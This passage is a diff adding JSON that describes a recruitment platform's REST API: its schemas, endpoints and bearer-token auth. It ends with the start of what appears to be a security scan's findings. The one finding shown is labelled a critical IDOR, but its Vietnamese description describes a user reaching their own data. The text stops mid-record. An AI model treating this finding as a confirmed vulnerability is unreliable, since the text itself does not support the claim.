+              "type": "integer",
+              "format": "int32"
+            },
+            "createdAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "company": {
+              "$ref": "#/components/schemas/CompanyUser"
+            }
+          }
+        },
+        "ResCreateResumeDTO": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "createdAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "createdBy": {
+              "type": "string"
+            }
+          }
+        },
+        "Pageable": {
+          "type": "object",
+          "properties": {
+            "page": {
+              "minimum": 0,
+              "type": "integer",
+              "format": "int32"
+            },
+            "size": {
+              "minimum": 1,
+              "type": "integer",
+              "format": "int32"
+            },
+            "sort": {
+              "type": "array",
+              "items": {
+                "type": "string"
+              }
+            }
+          }
+        },
+        "Meta": {
+          "type": "object",
+          "properties": {
+            "page": {
+              "type": "integer",
+              "format": "int32"
+            },
+            "pageSize": {
+              "type": "integer",
+              "format": "int32"
+            },
+            "pages": {
+              "type": "integer",
+              "format": "int32"
+            },
+            "total": {
+              "type": "integer",
+              "format": "int64"
+            }
+          }
+        },
+        "ResultPaginationDTO": {
+          "type": "object",
+          "properties": {
+            "meta": {
+              "$ref": "#/components/schemas/Meta"
+            },
+            "result": {
+              "type": "object"
+            }
+          }
+        },
+        "ResCreateJobDTO": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "name": {
+              "type": "string"
+            },
+            "location": {
+              "type": "string"
+            },
+            "salary": {
+              "type": "number",
+              "format": "double"
+            },
+            "quantity": {
+              "type": "integer",
+              "format": "int32"
+            },
+            "level": {
+              "type": "string",
+              "enum": [
+                "INTERN",
+                "FRESHER",
+                "JUNIOR",
+                "MIDDLE",
+                "SENIOR"
+              ]
+            },
+            "startDate": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "endDate": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "skills": {
+              "type": "array",
+              "items": {
+                "type": "string"
+              }
+            },
+            "createdAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "createdBy": {
+              "type": "string"
+            },
+            "active": {
+              "type": "boolean"
+            }
+          }
+        },
+        "ResUploadFileDTO": {
+          "type": "object",
+          "properties": {
+            "fileName": {
+              "type": "string"
+            },
+            "uploadedAt": {
+              "type": "string",
+              "format": "date-time"
+            }
+          }
+        },
+        "ReqLoginDTO": {
+          "required": [
+            "password",
+            "username"
+          ],
+          "type": "object",
+          "properties": {
+            "username": {
+              "type": "string"
+            },
+            "password": {
+              "type": "string"
+            }
+          }
+        },
+        "ResLoginDTO": {
+          "type": "object",
+          "properties": {
+            "user": {
+              "$ref": "#/components/schemas/UserLogin"
+            },
+            "access_token": {
+              "type": "string"
+            },
+            "refresh_token": {
+              "type": "string"
+            }
+          }
+        },
+        "UserLogin": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "email": {
+              "type": "string"
+            },
+            "name": {
+              "type": "string"
+            },
+            "role": {
+              "$ref": "#/components/schemas/Role"
+            }
+          }
+        },
+        "SpecificationUser": {
+          "type": "object"
+        },
+        "ResUserDTO": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "email": {
+              "type": "string"
+            },
+            "name": {
+              "type": "string"
+            },
+            "gender": {
+              "type": "string",
+              "enum": [
+                "FEMALE",
+                "MALE",
+                "OTHER"
+              ]
+            },
+            "address": {
+              "type": "string"
+            },
+            "age": {
+              "type": "integer",
+              "format": "int32"
+            },
+            "updatedAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "createdAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "company": {
+              "$ref": "#/components/schemas/CompanyUser"
+            },
+            "role": {
+              "$ref": "#/components/schemas/RoleUser"
+            }
+          }
+        },
+        "RoleUser": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "name": {
+              "type": "string"
+            }
+          }
+        },
+        "SpecificationSkill": {
+          "type": "object"
+        },
+        "SpecificationRole": {
+          "type": "object"
+        },
+        "SpecificationResume": {
+          "type": "object"
+        },
+        "JobResume": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "name": {
+              "type": "string"
+            }
+          }
+        },
+        "ResFetchResumeDTO": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "email": {
+              "type": "string"
+            },
+            "url": {
+              "type": "string"
+            },
+            "status": {
+              "type": "string",
+              "enum": [
+                "PENDING",
+                "REVIEWING",
+                "APPROVED",
+                "REJECTED"
+              ]
+            },
+            "createdAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "updatedAt": {
+              "type": "string",
+              "format": "date-time"
+            },
+            "createdBy": {
+              "type": "string"
+            },
+            "updatedBy": {
+              "type": "string"
+            },
+            "companyName": {
+              "type": "string"
+            },
+            "user": {
+              "$ref": "#/components/schemas/UserResume"
+            },
+            "job": {
+              "$ref": "#/components/schemas/JobResume"
+            }
+          }
+        },
+        "UserResume": {
+          "type": "object",
+          "properties": {
+            "id": {
+              "type": "integer",
+              "format": "int64"
+            },
+            "name": {
+              "type": "string"
+            }
+          }
+        },
+        "SpecificationPermission": {
+          "type": "object"
+        },
+        "SpecificationJob": {
+          "type": "object"
+        },
+        "SpecificationCompany": {
+          "type": "object"
+        },
+        "UserGetAccount": {
+          "type": "object",
+          "properties": {
+            "user": {
+              "$ref": "#/components/schemas/UserLogin"
+            }
+          }
+        }
+      },
+      "securitySchemes": {
+        "Bearer Authentication": {
+          "type": "http",
+          "scheme": "bearer",
+          "bearerFormat": "JWT"
+        }
+      }
+    }
+  },
+  "endpoints": [
+    {
+      "path": "/api/v1/users",
+      "method": "GET",
+      "operation_id": "getAllUser",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "user-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationUser"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/users",
+      "method": "POST",
+      "operation_id": "createNewUser",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "user-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/User"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResCreateUserDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/users",
+      "method": "PUT",
+      "operation_id": "updateUser",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "user-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/User"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResUpdateUserDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/subscribers",
+      "method": "POST",
+      "operation_id": "create",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "subscriber-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Subscriber"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Subscriber"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/subscribers",
+      "method": "PUT",
+      "operation_id": "update",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "subscriber-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Subscriber"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Subscriber"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/skills",
+      "method": "GET",
+      "operation_id": "getAll",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "skill-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationSkill"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/skills",
+      "method": "POST",
+      "operation_id": "create_1",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "skill-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Skill"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Skill"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/skills",
+      "method": "PUT",
+      "operation_id": "update_1",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "skill-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Skill"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Skill"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/roles",
+      "method": "GET",
+      "operation_id": "getPermissions",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "role-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationRole"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/roles",
+      "method": "POST",
+      "operation_id": "create_2",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "role-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Role"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Role"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/roles",
+      "method": "PUT",
+      "operation_id": "update_2",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "role-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Role"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Role"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/resumes",
+      "method": "GET",
+      "operation_id": "fetchAll",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "resume-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationResume"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/resumes",
+      "method": "POST",
+      "operation_id": "create_3",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "resume-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Resume"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResCreateResumeDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/resumes",
+      "method": "PUT",
+      "operation_id": "update_3",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "resume-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Resume"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResUpdateResumeDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/permissions",
+      "method": "GET",
+      "operation_id": "getPermissions_1",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "permission-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationPermission"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/permissions",
+      "method": "POST",
+      "operation_id": "create_4",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "permission-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Permission"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Permission"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/permissions",
+      "method": "PUT",
+      "operation_id": "update_4",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "permission-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Permission"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Permission"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/jobs",
+      "method": "GET",
+      "operation_id": "getAllJob",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "job-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationJob"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/jobs",
+      "method": "POST",
+      "operation_id": "create_5",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "job-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Job"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResCreateJobDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/jobs",
+      "method": "PUT",
+      "operation_id": "update_5",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "job-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Job"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResUpdateJobDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/companies",
+      "method": "GET",
+      "operation_id": "getCompany",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "company-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "spec",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/SpecificationCompany"
+          }
+        },
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "spec",
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/companies",
+      "method": "POST",
+      "operation_id": "createCompany",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "company-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Company"
+      },
+      "responses": {
+        "200": {
+          "type": "object"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/companies",
+      "method": "PUT",
+      "operation_id": "updateCompany",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "company-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/Company"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Company"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/subscribers/skills",
+      "method": "POST",
+      "operation_id": "getSubscribersSkill",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "subscriber-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Subscriber"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/resumes/by-user",
+      "method": "POST",
+      "operation_id": "fetchResumeByUser",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "resume-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "pageable",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "$ref": "#/components/schemas/Pageable"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "pageable"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResultPaginationDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/files",
+      "method": "GET",
+      "operation_id": "download",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "file-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "fileName",
+          "in": "query",
+          "required": false,
+          "schema": {
+            "type": "string"
+          }
+        },
+        {
+          "name": "folder",
+          "in": "query",
+          "required": false,
+          "schema": {
+            "type": "string"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "fileName",
+        "folder"
+      ],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "type": "string",
+          "format": "binary"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/files",
+      "method": "POST",
+      "operation_id": "upload",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "file-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "folder",
+          "in": "query",
+          "required": true,
+          "schema": {
+            "type": "string"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [
+        "folder"
+      ],
+      "request_body": {
+        "type": "object",
+        "properties": {
+          "file": {
+            "type": "string",
+            "format": "binary"
+          }
+        }
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResUploadFileDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/auth/register",
+      "method": "POST",
+      "operation_id": "register",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "auth-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/User"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResCreateUserDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/auth/logout",
+      "method": "POST",
+      "operation_id": "logout",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "auth-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/auth/login",
+      "method": "POST",
+      "operation_id": "login",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "auth-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": {
+        "$ref": "#/components/schemas/ReqLoginDTO"
+      },
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResLoginDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/users/{id}",
+      "method": "GET",
+      "operation_id": "getUserById",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "user-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResUserDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/users/{id}",
+      "method": "DELETE",
+      "operation_id": "deleteUser",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "user-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/roles/{id}",
+      "method": "GET",
+      "operation_id": "getById",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "role-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Role"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/roles/{id}",
+      "method": "DELETE",
+      "operation_id": "delete_1",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "role-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/resumes/{id}",
+      "method": "GET",
+      "operation_id": "fetchById",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "resume-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResFetchResumeDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/resumes/{id}",
+      "method": "DELETE",
+      "operation_id": "delete_2",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "resume-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/jobs/{id}",
+      "method": "GET",
+      "operation_id": "getJob",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "job-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Job"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/jobs/{id}",
+      "method": "DELETE",
+      "operation_id": "delete_4",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "job-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/email",
+      "method": "GET",
+      "operation_id": "sendSimpleEmail",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "email-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "type": "string"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/companies/{id}",
+      "method": "GET",
+      "operation_id": "fetchCompanyById",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "company-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/Company"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/companies/{id}",
+      "method": "DELETE",
+      "operation_id": "deleteCompany",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "company-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/auth/refresh",
+      "method": "GET",
+      "operation_id": "getRefreshToken",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "auth-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "refresh_token",
+          "in": "cookie",
+          "required": false,
+          "schema": {
+            "type": "string",
+            "default": "abc"
+          }
+        }
+      ],
+      "path_params": [],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/ResLoginDTO"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/auth/account",
+      "method": "GET",
+      "operation_id": "getAccount",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "auth-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "$ref": "#/components/schemas/UserGetAccount"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/",
+      "method": "GET",
+      "operation_id": "getHelloWorld",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "hello-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [],
+      "path_params": [],
+      "query_params": [],
+      "request_body": null,
+      "responses": {
+        "200": {
+          "type": "string"
+        }
+      },
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/skills/{id}",
+      "method": "DELETE",
+      "operation_id": "delete",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "skill-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    },
+    {
+      "path": "/api/v1/permissions/{id}",
+      "method": "DELETE",
+      "operation_id": "delete_3",
+      "summary": "",
+      "description": "",
+      "tags": [
+        "permission-controller"
+      ],
+      "requires_auth": true,
+      "parameters": [
+        {
+          "name": "id",
+          "in": "path",
+          "required": true,
+          "schema": {
+            "type": "integer",
+            "format": "int64"
+          }
+        }
+      ],
+      "path_params": [
+        "id"
+      ],
+      "query_params": [],
+      "request_body": null,
+      "responses": {},
+      "deprecated": false
+    }
+  ],
+  "created_at": "2025-12-18T08:34:50.138051",
+  "results": {
+    "findings": [
+      {
+        "type": "IDOR",
+        "severity": "CRITICAL",
+        "description": "K\u1ebb t\u1ea5n c\u00f4ng c\u00f3 th\u1ec3 truy c\u1eadp d\u1eef li\u1ec7u PRIVATE c\u1ee7a ch\u1ee7 s\u1edf h\u1eefu token h\u1ee3p l\u1ec7 c\u1ee7a ri\u00eang h\u1ecd",
